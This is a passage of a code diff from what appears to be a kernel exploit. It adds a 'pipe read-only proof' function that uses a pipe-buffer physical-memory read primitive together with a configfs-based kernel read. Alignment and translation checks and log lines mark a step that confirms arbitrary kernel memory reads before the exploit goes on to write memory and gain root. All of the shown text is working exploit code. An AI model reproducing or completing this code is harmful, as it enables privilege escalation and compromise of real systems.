+    pr_warning("pipe read-only proof stopped: marker correlation failed\n");
+    return 0;
+  }
+  if (!page_base || !pipebuf_addr || pipebuf_pipe_idx < 0 ||
+      pipebuf_pipe_idx >= PIPE_RECLAIM ||
+      (page_base & (ORDER3_SIZE - 1)) != 0) {
+    pr_error("pipe read-only proof missing aligned scratch page or "
+             "correlated buffer base=%016zx buf=%016zx idx=%d\n",
+             page_base, pipebuf_addr, pipebuf_pipe_idx);
+    errno = ENODATA;
+    return 0;
+  }
+
+  const size_t tail_size = ORDER3_SIZE % MM_STRUCT_SZ;
+  if (tail_size < PHYSRW_PROOF64_DELTA + sizeof(uint64_t) ||
+      sizeof(PHYS_READ_TAG) > tail_size) {
+    pr_error("pipe read-only proof scratch tail too small tail=%zu\n",
+             tail_size);
+    errno = ERANGE;
+    return 0;
+  }
+
+  uintptr_t proof_addr = page_base + PHYSRW_PROOF_OFF;
+  uintptr_t proof64_addr = proof_addr + PHYSRW_PROOF64_DELTA;
+  if (!is_direct_ptr(proof_addr) || !is_direct_ptr(proof64_addr) ||
+      proof_addr < page_base || proof64_addr < proof_addr ||
+      (proof_addr & ~(PAGE_SIZE - 1)) !=
+          (proof64_addr & ~(PAGE_SIZE - 1)) ||
+      (proof_addr & (PAGE_SIZE - 1)) + sizeof(PHYS_READ_TAG) > PAGE_SIZE ||
+      (proof64_addr & (PAGE_SIZE - 1)) + sizeof(uint64_t) > PAGE_SIZE ||
+      page_to_direct(direct_to_page(proof_addr)) !=
+          (proof_addr & ~(PAGE_SIZE - 1)) ||
+      page_to_direct(direct_to_page(proof64_addr)) !=
+          (proof64_addr & ~(PAGE_SIZE - 1))) {
+    pr_error("pipe read-only proof scratch bounds or translation invalid "
+             "addr=%016zx addr64=%016zx tail=%zu\n",
+             proof_addr, proof64_addr, tail_size);
+    errno = EFAULT;
+    return 0;
+  }
+
+  unsigned char expected_bytes[sizeof(PHYS_READ_TAG)] = {0};
+  unsigned char configfs_bytes[sizeof(PHYS_READ_TAG)] = {0};
+  unsigned char pipe_bytes[sizeof(PHYS_READ_TAG)] = {0};
+  uint64_t expected64 = 0;
+  uint64_t configfs64 = UINT64_MAX;
+  uint64_t pipe64 = UINT64_MAX;
+
+  errno = 0;
+  ssize_t configfs_bytes_ret = kernel_read_data(
+      fd, proof_addr, configfs_bytes, sizeof(configfs_bytes));
+  int configfs_bytes_errno = errno;
+  errno = 0;
+  ssize_t configfs64_ret =
+      kernel_read_data(fd, proof64_addr, &configfs64, sizeof(configfs64));
+  int configfs64_errno = errno;
+  int configfs_zero =
+      configfs_bytes_ret == (ssize_t)sizeof(configfs_bytes) &&
+      configfs64_ret == (ssize_t)sizeof(configfs64) &&
+      memcmp(configfs_bytes, expected_bytes, sizeof(configfs_bytes)) == 0 &&
+      configfs64 == expected64;
+  pr_info("pipe read-only proof configfs preimage bytes=%zd/%d "
+          "u64=%zd/%d zero=%d addr=%016zx addr64=%016zx\n",
+          configfs_bytes_ret, configfs_bytes_errno, configfs64_ret,
+          configfs64_errno, configfs_zero, proof_addr, proof64_addr);
+  if (!configfs_zero) {
+    pr_warning("pipe read-only proof rejected nonzero or unreadable "
+               "scratch preimage; no scratch-data writes attempted\n");
+    errno = EIO;
+    return 0;
+  }
+
+  errno = 0;
+  int pipe_bytes_ok = pipe_phys_read_data(
+      fd, proof_addr, pipe_bytes, sizeof(pipe_bytes));
+  int pipe_bytes_errno = errno;
+  errno = 0;
+  int pipe64_ok =
+      pipe_phys_read_data(fd, proof64_addr, &pipe64, sizeof(pipe64));
+  int pipe64_errno = errno;
+  int pipe_match = pipe_bytes_ok && pipe64_ok &&
+                   memcmp(pipe_bytes, configfs_bytes,
+                          sizeof(pipe_bytes)) == 0 &&
+                   pipe64 == configfs64;
+  pr_info("pipe read-only proof result bytes_ok=%d/%d u64_ok=%d/%d "
+          "match=%d scratch_data_write=0 root=0\n",
+          pipe_bytes_ok, pipe_bytes_errno, pipe64_ok, pipe64_errno,
+          pipe_match);
+#if defined(RMG_DIAG_DURABLE_LOG) && RMG_DIAG_DURABLE_LOG
+  rmg_diag_checkpoint("pipe-readonly-proof-result", pipe_match,
+                      pipebuf_pipe_idx);
+#endif
+  if (!pipe_match) {
+    errno = EIO;
+    return 0;
+  }
+  return 1;
+}
 
 #if defined(APP_PHYS_P0_ORACLE) && APP_PHYS_P0_ORACLE
 static int pipe_write_full(int fd, const void *data, size_t size) {
